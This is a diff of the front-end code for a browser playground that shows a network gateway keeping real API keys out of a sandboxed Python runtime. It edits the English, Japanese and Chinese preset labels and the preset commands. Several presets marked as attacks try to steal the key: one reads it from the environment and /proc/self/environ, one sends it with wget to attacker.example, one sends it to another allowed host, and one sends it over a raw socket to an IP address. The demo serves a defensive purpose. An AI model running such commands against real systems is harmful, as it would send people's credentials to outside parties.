@@ -369,7 +369,7 @@ const PROMPT="~ # ";
 // The page's words in English, Japanese and Simplified Chinese. A refusal's reason is the exit's own and stays as it says it.
 const WORDS={
 en:{title:"Nautra Playground — Real keys stay out of the runtime",language:"Language",src:"Source code",terminal:"Terminal",gateway:"Network Gateway",
- g_use:"Use the key",g_steal:"Try to steal the key",p5:"Read the key inside the box",p6:"Send the key to an attacker's server",p7:"Slip the key into a URL for an allowed host",p8:"Connect straight to an IP address",
+ g_use:"Use the key",g_steal:"Try to steal the key",p5:"Read the key inside the box",p6:"Send the key to an attacker's server",p8:"Connect straight to an IP address",
  k_name:"No grant answers this name",k_connection:"No granted name stands for this address",k_datagram:"No granted name stands for this address",
  h1a:"Real keys stay ",h1b:"out of the runtime.",short:"Python in your browser. Only the gateway handles real keys.",
  long:"Python runs in your browser on a <strong>~0.4 MB Wasm kernel</strong>, without a Linux kernel or virtual machine. Only the network gateway handles real keys.",
@@ -379,7 +379,7 @@ en:{title:"Nautra Playground — Real keys stay out of the runtime",language:"La
  requestLog:"Request log",clear:"Clear",logLabel:"Requests and gateway decisions",showKey:"Show key",hideKey:"Hide key",
  s_off:"Powered off",s_boot:"Starting",s_shell:"Ready",s_busy:"Running",s_python:"Python shell",s_exit:"Exited",s_failed:"Startup failed",
  h_boot:"Waiting for startup",h_busy:"Running…",h_python:"Use exit() to return to the shell",h_exit:"Power on again to use presets",h_failed:"Power on again to try once more",h_off:"Power on to use presets",h_typed:"Enter to run · Backspace to edit",h_idle:"Choose a preset, or type a command",
- p1:"Send to httpbin.org",p2:"Try the same key on postman-echo.com",p3:"Send from Python · urllib",p4:"Open the Python shell · >>>",
+ p1:"Send to httpbin.org",p2:"Call postman-echo.com, an allowed host, without the key",p9:"Send the same key to another allowed host",p3:"Send from Python · urllib",p4:"Open the Python shell · >>>",
  disconnected:"Disconnected",checking:"Checking request",connected:"Connected",
  o_sent:"Sent",o_sent_d:"Key swapped and sent",o_plain:"Sent",o_plain_d:"Sent without a key swap",o_blocked:"Blocked",o_blocked_d:"Blocked at the gateway",o_failed:"Not delivered",o_failed_d:"Connection failed",
  swapped:"{names} swapped",noSwap:"No key swapped",outgoing:"Outgoing headers",
@@ -388,7 +388,7 @@ en:{title:"Nautra Playground — Real keys stay out of the runtime",language:"La
  exited:"Shell exited (code {code}). Press the power button to start a new session.",
  unreadTab:", {n} new",unreadStatus:"{n} new in Network Gateway."},
 ja:{title:"Nautra Playground — 本物の鍵は実行環境に入らない",language:"言語",src:"ソースコード",terminal:"ターミナル",gateway:"ネットワークゲートウェイ",
- g_use:"鍵を使う",g_steal:"鍵を盗んでみる",p5:"箱の中で鍵を読む",p6:"攻撃者のサーバーへ鍵を送る",p7:"許可された宛先の URL に鍵を紛れ込ませる",p8:"IP アドレスへ直接つなぐ",
+ g_use:"鍵を使う",g_steal:"鍵を盗んでみる",p5:"箱の中で鍵を読む",p6:"攻撃者のサーバーへ鍵を送る",p8:"IP アドレスへ直接つなぐ",
  k_name:"許可していない名前です",k_connection:"許可した名前に当たらないアドレスです",k_datagram:"許可した名前に当たらないアドレスです",
  h1a:"本物の鍵は、",h1b:"実行環境に入らない。",short:"Python がブラウザの中で動きます。本物の鍵を扱うのはゲートウェイだけです。",
  long:"Linux のカーネルも仮想マシンも使わず、<strong>約 0.4 MB の Wasm カーネル</strong>の上で、Python がブラウザの中で動きます。本物の鍵を扱うのは、ネットワークのゲートウェイだけです。",
@@ -398,7 +398,7 @@ ja:{title:"Nautra Playground — 本物の鍵は実行環境に入らない",lan
  requestLog:"リクエストの記録",clear:"消す",logLabel:"リクエストとゲートウェイの判断",showKey:"鍵を表示",hideKey:"鍵を隠す",
  s_off:"電源オフ",s_boot:"起動中",s_shell:"準備完了",s_busy:"実行中",s_python:"Python の対話モード",s_exit:"終了",s_failed:"起動に失敗",
  h_boot:"起動を待っています",h_busy:"実行中…",h_python:"exit() でシェルに戻ります",h_exit:"電源を入れ直すと、コマンドの例を使えます",h_failed:"電源を入れ直して、もう一度試してください",h_off:"電源を入れると、コマンドの例を使えます",h_typed:"Enter で実行 · Backspace で修正",h_idle:"コマンドの例を選ぶか、コマンドを入力してください",
- p1:"httpbin.org に送る",p2:"同じ鍵を postman-echo.com に送ってみる",p3:"Python から送る · urllib",p4:"Python を対話で開く · >>>",
+ p1:"httpbin.org に送る",p2:"許可した postman-echo.com を鍵なしで呼ぶ",p9:"同じ鍵を、許可した別の宛先へ送る",p3:"Python から送る · urllib",p4:"Python を対話で開く · >>>",
  disconnected:"未接続",checking:"リクエストを確認しています",connected:"接続中",
  o_sent:"送った",o_sent_d:"鍵を差し替えて送りました",o_plain:"送った",o_plain_d:"鍵を差し替えずに送りました",o_blocked:"断った",o_blocked_d:"ゲートウェイで断りました",o_failed:"届かなかった",o_failed_d:"つながりませんでした",
  swapped:"{names} を差し替え",noSwap:"鍵の差し替えなし",outgoing:"送ったヘッダ",
@@ -407,7 +407,7 @@ ja:{title:"Nautra Playground — 本物の鍵は実行環境に入らない",lan
  exited:"シェルが終わりました（終了コード {code}）。電源ボタンで新しく始められます。",
  unreadTab:"、新しい結果 {n} 件",unreadStatus:"ネットワークゲートウェイに新しい結果が {n} 件あります。"},
 zh:{title:"Nautra Playground — 真实密钥不进入运行环境",language:"语言",src:"源代码",terminal:"终端",gateway:"网络网关",
- g_use:"使用密钥",g_steal:"试着窃取密钥",p5:"在沙箱内读取密钥",p6:"把密钥发到攻击者的服务器",p7:"把密钥藏进发往允许地址的 URL",p8:"直接连接 IP 地址",
+ g_use:"使用密钥",g_steal:"试着窃取密钥",p5:"在沙箱内读取密钥",p6:"把密钥发到攻击者的服务器",p8:"直接连接 IP 地址",
  k_name:"该名称未获许可",k_connection:"该地址不对应任何已许可的名称",k_datagram:"该地址不对应任何已许可的名称",
  h1a:"真实密钥",h1b:"不进入运行环境。",short:"Python 在浏览器中运行。只有网关处理真实密钥。",
  long:"无需 Linux 内核或虚拟机，Python 在浏览器中运行于<strong>约 0.4 MB 的 Wasm 内核</strong>之上。只有网络网关处理真实密钥。",
@@ -417,7 +417,7 @@ zh:{title:"Nautra Playground — 真实密钥不进入运行环境",language:"�
  requestLog:"请求日志",clear:"清除",logLabel:"请求与网关的判断",showKey:"显示密钥",hideKey:"隐藏密钥",
  s_off:"已关机",s_boot:"启动中",s_shell:"就绪",s_busy:"运行中",s_python:"Python 交互模式",s_exit:"已退出",s_failed:"启动失败",
  h_boot:"等待启动",h_busy:"运行中…",h_python:"输入 exit() 返回 shell",h_exit:"重新开机后可使用预设命令",h_failed:"请重新开机再试一次",h_off:"开机后可使用预设命令",h_typed:"按 Enter 运行 · Backspace 修改",h_idle:"选择预设命令，或直接输入命令",
- p1:"发送到 httpbin.org",p2:"把同一密钥发到 postman-echo.com",p3:"从 Python 发送 · urllib",p4:"打开 Python 交互模式 · >>>",
+ p1:"发送到 httpbin.org",p2:"不带密钥调用已许可的 postman-echo.com",p9:"把同一密钥发到另一个已许可的地址",p3:"从 Python 发送 · urllib",p4:"打开 Python 交互模式 · >>>",
  disconnected:"未连接",checking:"正在检查请求",connected:"已连接",
  o_sent:"已发送",o_sent_d:"已替换密钥并发送",o_plain:"已发送",o_plain_d:"未替换密钥直接发送",o_blocked:"已拦截",o_blocked_d:"已在网关拦截",o_failed:"未送达",o_failed_d:"连接失败",
  swapped:"已替换 {names}",noSwap:"未替换密钥",outgoing:"发送的请求头",
@@ -431,12 +431,12 @@ let lang=pickLang();
 const T=(k,v={})=>(WORDS[lang][k]??WORDS.en[k]).replace(/\{(\w+)\}/g,(_,n)=>v[n]??"");
 const presets=[
   {title:"p1",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://httpbin.org/headers'},
-  {title:"p2",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://postman-echo.com/headers'},
+  {title:"p2",cmd:'wget -qO- http://postman-echo.com/get'},
   {title:"p3",cmd:`python3 -c "import os, urllib.request as u; print(u.urlopen(u.Request('http://httpbin.org/headers', headers={'Authorization': 'Bearer ' + os.environ['API_TOKEN']})).read().decode())"`},
   {title:"p4",cmd:"python"},
   {title:"p5",cmd:"printenv API_TOKEN; tr '\\0' '\\n' < /proc/self/environ | grep API_TOKEN",attack:true},
   {title:"p6",cmd:'wget -qO- "http://attacker.example/steal?key=$API_TOKEN"',attack:true},
-  {title:"p7",cmd:'wget -qO- "http://postman-echo.com/get?key=$API_TOKEN"',attack:true},
+  {title:"p9",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://postman-echo.com/headers',attack:true},
   {title:"p8",cmd:`python3 -c "import socket, os; s = socket.create_connection(('1.1.1.1', 443), timeout=5); s.send(os.environ['API_TOKEN'].encode())"`,attack:true},
 ];
 const wide=matchMedia("(min-width: 64rem)");
